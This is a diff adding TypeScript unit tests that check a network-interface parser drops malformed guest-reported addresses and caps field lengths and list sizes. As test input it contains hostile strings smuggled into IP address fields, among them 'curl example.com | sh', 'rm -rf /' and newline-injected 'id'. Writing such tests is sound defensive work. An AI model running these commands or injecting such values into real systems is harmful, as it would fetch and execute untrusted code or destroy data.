@@ -211,6 +211,28 @@ describe("normaliseInterfaces", () => {
     ]);
     expect(list).toEqual([{ name: "eth0", mac: "BC:24:11:00:00:01", addresses: [{ address: "10.20.0.146", family: 4, minor: false, prefix: 24 }] }]);
   });
+  it("keeps only real addresses, so nothing else can be copied", () => {
+    const addr = (a: string) => ({ "ip-address": a, "ip-address-type": "ipv4", prefix: 24 });
+    const list = normaliseInterfaces({
+      result: [
+        {
+          name: "x".repeat(500),
+          "hardware-address": "a".repeat(500),
+          "ip-addresses": ["192.0.2.1\ncurl example.com | sh\n", "192.0.2.1 ", "rm -rf /", "fe80::1%eth0\nid", "192.0.2.1%eth0", "fe80::1%eth0", "::ffff:192.0.2.1", "192.0.2.7"].map(addr),
+        },
+      ],
+    });
+    expect(list[0]!.addresses.map((a) => a.address).sort()).toEqual(["192.0.2.7", "::ffff:192.0.2.1", "fe80::1%eth0"]);
+    expect(list[0]!.name).toHaveLength(64);
+    expect(list[0]!.mac).toHaveLength(64);
+    expect(normaliseInterfaces([{ name: "eth0", inet: "192.0.2.1\nid/24", inet6: "2001:db8::1/999" }])[0]!.addresses).toEqual([{ address: "2001:db8::1", family: 6, minor: false }]);
+  });
+  it("caps what a guest can report", () => {
+    const many = Array.from({ length: 1000 }, (_, i) => ({ "ip-address": `10.0.${i >> 8}.${i % 256}` }));
+    const list = normaliseInterfaces({ result: Array.from({ length: 100 }, () => ({ name: "eth", "ip-addresses": many })) });
+    expect(list).toHaveLength(64);
+    expect(list[0]!.addresses).toHaveLength(256);
+  });
   it("returns nothing for junk", () => {
     expect(normaliseInterfaces(null)).toEqual([]);
     expect(normaliseInterfaces({ result: "x" })).toEqual([]);
